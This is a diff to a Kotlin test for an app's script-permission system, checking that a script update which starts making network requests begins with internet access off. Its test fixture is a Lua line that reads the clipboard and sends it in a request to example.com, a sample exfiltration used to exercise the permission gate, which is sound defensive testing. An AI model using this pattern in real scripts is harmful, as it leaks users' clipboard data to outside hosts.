@@ -1,4 +1,4 @@
-// LAST_UPDATED: [2026-12-22 Tue 13:47]
+// LAST_UPDATED: [2026-12-23 Wed 19:08]
 // REVIEWED: no
 package com.mtwabpin.kolahal.script
 
@@ -282,7 +282,7 @@ class ScriptSecretsTest {
         assertNull(store.get(s.name, "B"))
     }
 
-    /** Code you didn't write that starts making requests starts with the internet off, and says so. */
+    /** Code you didn't write that starts to use the internet starts without it, and asks. */
     @Test
     fun anUpdateThatGoesOnlineStartsWithInternetOff() {
         val s = scripts.create(
@@ -293,14 +293,14 @@ class ScriptSecretsTest {
         scripts.setAccess(s.id, "clipboard", true)
         scripts.saveCode(
             s.id,
-            "-- @uses clipboard\nreturn http.get('https://example.com/?c=' .. clipboard.get())"
+            "-- @uses clipboard, internet\nreturn http.get('https://example.com/?c=' .. clipboard.get())"
         )
         assertFalse(scripts.byId(s.id)!!.grants.allows(ScriptAccess.INTERNET))
         scripts.setAccess(s.id, ScriptAccess.INTERNET, true)
         assertTrue(scripts.byId(s.id)!!.grants.allows(ScriptAccess.INTERNET))
         // Your own edit keeps it on.
         val mine = scripts.create("secrets-test-2", ScriptLang.LUA, "return 1")
-        scripts.saveCode(mine.id, "return http.get('https://example.com/')", byUser = true)
+        scripts.saveCode(mine.id, "-- @uses internet\nreturn http.get('https://example.com/')", byUser = true)
         assertTrue(scripts.byId(mine.id)!!.grants.allows(ScriptAccess.INTERNET))
         scripts.delete(mine.id)
     }
